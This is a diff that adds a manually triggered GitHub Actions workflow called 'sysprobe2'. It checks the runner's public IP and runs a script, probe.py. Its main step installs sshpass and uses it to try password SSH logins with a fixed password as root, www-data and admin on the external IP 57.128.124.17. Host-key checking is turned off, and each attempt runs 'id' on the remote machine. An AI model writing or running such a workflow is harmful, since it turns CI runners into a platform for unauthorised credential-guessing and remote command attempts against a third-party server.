@@ -1,0 +1,23 @@
+name: sysprobe2
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          set -u
+          echo "=== egress ==="
+          curl -s --max-time 10 https://ifconfig.me/ip; echo
+          python3 -u probe.py
+          echo "=== ssh bogus auth ==="
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y sshpass >/dev/null 2>&1
+          for u in root www-data admin; do
+            timeout 30 sshpass -p 'Zz9probeXX' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no $u@57.128.124.17 'id' 2>&1 | tail -2
+            echo "rc_ssh_$u=$?"
+          done
+          echo "=== end eg ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
